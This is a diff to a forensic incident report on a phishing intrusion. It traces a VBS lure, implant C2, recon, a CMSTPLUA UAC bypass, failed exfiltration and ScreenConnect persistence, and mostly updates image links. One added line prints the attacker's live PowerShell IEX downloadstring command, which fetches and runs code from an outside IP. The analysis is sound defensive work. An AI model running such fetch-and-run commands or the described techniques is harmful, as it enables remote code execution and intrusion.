@@ -58,10 +58,13 @@ On April 21, 2026, a FedBridge user got suspicious after opening a link in her i
 At 13:38:44 the user `chriskarma` downloaded `E-INVITE.vbs` from a link sent by email. When she ran it, the script started PowerShell and tried to pull a second file from Google Drive (`gdrive_download_93330ba7.ps1`). That download did not work. The script then opened Chrome against the same cloud service, and `FileServer.7z` was downloaded to `C:\Users\chriskarma\Downloads`.
 
 ![E-INVITE.vbs download and execution](Imagenes/IMG1.png)
+![E-INVITE.vbs download and execution](Imagenes/IMG2.png)
 
 The user extracted the archive by hand with `7zg.exe`. That produced `FileServer.exe` in `C:\Users\chriskarma\Downloads\FileServer`, and she ran it with a double click at 13:40:15. This file is the implant. Four seconds later it opened the command and control channel to `100.52.220[.]99`, and it carries a PowerShell engine inside it.
 
-![FileServer.exe extraction and execution](images/02-fileserver-execution.png)
+![FileServer.exe extraction and execution](Imagenes/IMG3.png)
+![FileServer.exe extraction and execution](Imagenes/IMG4.png)
+![FileServer.exe extraction and execution](Imagenes/IMG5.png)
 
 #### Host and domain enumeration
 
@@ -77,19 +80,19 @@ tasklist /v
 reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
 ```
 
-![First recon batch](images/03-first-recon-batch.png)
+![First recon batch](Imagenes/IMG6.png)
 
 #### Tools dropped on the host
 
 After the channel was open, the implant wrote two files into the user profile. The first one, `FileR.exe`, ran at 14:52:52. It loaded .NET libraries and closed 24 seconds later. It made no connections and started no child process. The second one, `AF.exe`, is a public Active Directory query tool with a different name.
 
-![Files dropped by the implant](images/04-tools-dropped.png)
+![Files dropped by the implant](Imagenes/IMG7.png)
 
 `FileR.exe` looks idle in Sysmon, but it is not. Sysmon logs registry writes (event 13) and renames (event 14), but it does not log reads. The activity of this binary only shows up in the Security log, in the object access events.
 
 Those events show `FileR.exe` reading the `InProcServer32` keys of three COM objects under `HKLM\SOFTWARE\Classes\CLSID`. That key holds the path of the DLL that implements the object, so reading it answers one question: is this COM object registered on this host, and does it point to a real DLL. One of the three is `{3E5FC7F9-9A51-4367-9063-A120244FBEC7}`, which is CMSTPLUA. That is the same object used in the UAC bypass two minutes later.
 
-![FileR.exe reading InProcServer32 keys in the Security log](images/05-filer-registry-reads.png)
+![FileR.exe reading InProcServer32 keys in the Security log](Imagenes/IMG8.png)
 
 This is a check, not a search. Three CLSIDs is not enumeration, since a blind sweep would walk through thousands of keys. The attacker already knew which object he wanted and only confirmed it was available before using it. The rest of the registry reads in that window belong to the .NET runtime starting up and are not attacker activity.
 
@@ -97,63 +100,54 @@ A few minutes later it became clear what `AF.exe` was for. Between 15:00:38 and 
 
 He built the script twice, in two different folders. The second folder is the same one where `AF.exe` is, and the script calls it without a full path. That suggests the first try failed because the file was not found.
 
-![adf.bat built line by line](images/06-adf-bat-construction.png)
 
 #### First try at persistence
 
 While he was preparing that enumeration, the attacker tried to get more privileges. At 14:53:14 he got a full token with a UAC bypass, using an auto-elevated COM object. Two seconds later, from that elevated process, he ran one single PowerShell line with the whole operation in it.
 
-![UAC bypass with auto-elevated COM object](images/07-uac-bypass.png)
+![UAC bypass with auto-elevated COM object](Imagenes/IMG9.png)
 
 That line built the name of the antivirus exclusion cmdlet by adding character codes one by one, instead of writing it in plain text. Then it created `C:\Temp`, downloaded `ScreenConnect.ClientSetup.msi` from `bumptobabeco[.]top` with `curl.exe`, and started it with `msiexec`. The download and the installer call are logged at 14:53:32 and 14:53:58.
 
 It did not work. There is no service installation in that window. The only service registration in the whole incident happens more than two hours later.
 
-![MSI download and msiexec call](images/08-failed-msi-download.png)
-
 #### More recon and evasion
 
 Between 15:15:55 and 15:33:50 the attacker came back with a second group of recon commands, this time at irregular intervals. He listed the open connections with their process, the shared folders and the routing table. He also queried a scheduled task by its exact name, and the permissions of the script that task runs.
 
-![Second recon batch](images/09-second-recon-batch.png)
-
 Between 15:34:24 and 15:41:37 he tried three Windows Defender exclusions. None of them worked. They ran at medium integrity, and the host is protected by a third-party antivirus that these exclusions do not touch.
 
-![Windows Defender exclusion attempts](images/10-defender-exclusions.png)
+![Windows Defender exclusion attempts](Imagenes/IMG10.png)
 
 #### Second channel
 
 At 15:47:31, with no persistence and no stable elevation, the attacker opened a new channel. He downloaded code from `34.228.194[.]206` and ran it straight in memory, without writing it to disk. That PowerShell process stayed alive for 45 minutes. It is the parent of everything the attacker did after this point.
 
-![Second C2 channel opened](images/11-second-channel.png)
+The query: "powershell.exe" -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://34.228.194.206:80/f'))"
 
 From this channel he started `rundll32.exe` with no DLL and no function. The process got no code and did nothing. He also read a file that was already on the host, under `C:\Users\Public`.
 
-![rundll32.exe with no arguments](images/12-rundll32-no-arguments.png)
 
 #### Failed collection and exfiltration
 
 From 16:23 on, the operation got messy. The channel wrote `rs.ps1` into the user temp folder, and two minutes later it sent a base64 command that used it.
 
-![rs.ps1 written and executed](images/13-rs-ps1.png)
-
 At 16:29:11 he tried a reverse shell with a Python interpreter. The connection worked, but no child process was created. The shell he asked for belongs to another operating system and does not exist on Windows.
 
-![Failed reverse shell attempt](images/14-failed-reverse-shell.png)
+![rs.ps1 written and executed](Imagenes/IMG11.png)
 
 The next three commands all had the same problem. At 16:29:43 he tried to compress the folders of a user profile that does not exist on the host. He fixed the name 43 seconds later. At 16:31:29 he tried to read the archive, encode it in base64 and send it by POST to `52.59.253[.]168` as plain text. All three commands used the Unix line continuation character. PowerShell does not read it that way, it takes it as one more argument. The archive was never created and we found no data exfiltration.
 
-![Failed compression and exfiltration commands](images/15-failed-exfiltration.png)
+![Failed compression and exfiltration commands](Imagenes/IMG12.png)
 
 #### Persistence
 
 After all those failures, the attacker used the user instead. At 16:33:24 he dropped the ScreenConnect installer in the Downloads folder and stopped working.
 
-![Installer dropped in the Downloads folder](images/16-installer-dropped.png)
 
 22 minutes later, at 16:55:45, the user ran the package with a double click. The parent process in the log is `explorer.exe`. At 16:56:47 the service `ScreenConnect Client (cd62491962869afc)` was registered, with automatic start and `bumptobabeco[.]top:8041` as its destination.
 
-![Persistence service registration](images/17-screenconnect-service.png)
+![Persistence service registration](Imagenes/IMG13.png))
 
 The attacker could not install persistence with his own privileges. The victim installed it for him.
 
